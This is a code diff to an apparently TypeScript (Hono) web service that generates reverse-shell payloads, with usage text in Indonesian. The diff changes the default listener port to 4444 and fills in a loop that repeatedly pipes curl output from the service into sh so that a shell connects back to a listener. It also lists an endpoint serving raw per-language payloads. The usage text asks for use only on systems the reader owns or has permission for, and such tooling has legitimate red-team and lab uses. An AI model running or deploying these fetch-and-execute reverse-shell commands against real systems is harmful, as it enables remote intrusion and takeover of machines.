@@ -4,7 +4,7 @@ import { payloads, render, byId, languages } from './payloads';
 const app = new Hono();
 
 const DEFAULT_IP = '10.10.10.10';
-const DEFAULT_PORT = '1337';
+const DEFAULT_PORT = '4444';
 
 function parseHostPort(raw: string): { ip: string; port: string } | null {
   // /10.10.10.10:1337  |  /my.domain:1337  |  /my.domain  (port default)
@@ -77,7 +77,7 @@ pada sistem yang Anda miliki atau punya izin.
 
   3. Shell akan connect back ke listener Anda. Auto-reconnect:
 
-     while true; do curl <BASE_URL>/${DEFAULT_IP}:${DEFAULT_PORT} | sh; sleep 5; done
+     while true; do curl ${new URL(c.req.url).origin}/${DEFAULT_IP}:${DEFAULT_PORT} | sh; sleep 5; done
 
 Endpoint lain:
   /payload/:id?ip=&port=   payload mentah satu bahasa (mis. /payload/python3-tcp)
